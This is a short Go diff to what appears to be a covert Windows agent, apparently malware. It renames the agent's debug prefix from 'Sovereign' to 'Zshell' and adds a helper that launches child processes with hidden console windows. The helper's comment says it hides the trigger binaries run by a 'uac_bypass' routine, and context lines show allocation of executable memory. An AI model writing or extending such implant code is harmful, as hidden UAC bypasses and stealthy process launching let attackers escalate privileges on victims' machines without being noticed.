@@ -259,7 +259,7 @@ func allocateLocalRX(data []byte) (uintptr, error) {
 
 func debugLog(msg string) {
 	if Debug {
-		p, _ := syscall.UTF16PtrFromString("[Sovereign] " + msg)
+		p, _ := syscall.UTF16PtrFromString("[Zshell] " + msg)
 		procOutputDebugStringW.Call(uintptr(unsafe.Pointer(p)))
 	}
 }
@@ -270,7 +270,7 @@ func logDebug(msg string) {
 
 func logDebugf(format string, args ...interface{}) {
 	if Debug {
-		p, _ := syscall.UTF16PtrFromString("[Sovereign] " + fmt.Sprintf(format, args...))
+		p, _ := syscall.UTF16PtrFromString("[Zshell] " + fmt.Sprintf(format, args...))
 		procOutputDebugStringW.Call(uintptr(unsafe.Pointer(p)))
 	}
 }
@@ -279,6 +279,16 @@ func applyHideWindow(cmd *exec.Cmd) {
 	if cmd != nil {
 		cmd.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
 	}
+}
+
+// newHiddenCmd creates an exec.Cmd for name (with args) that never shows a
+// console window. Unlike applyHideWindow it covers the Start() of a child the
+// agent itself spawns, which would otherwise flash a window for the trigger
+// binaries uac_bypass launches.
+func newHiddenCmd(name string, args ...string) *exec.Cmd {
+	cmd := exec.Command(name, args...)
+	applyHideWindow(cmd)
+	return cmd
 }
 
 func setShellProcGroup(cmd *exec.Cmd) {}
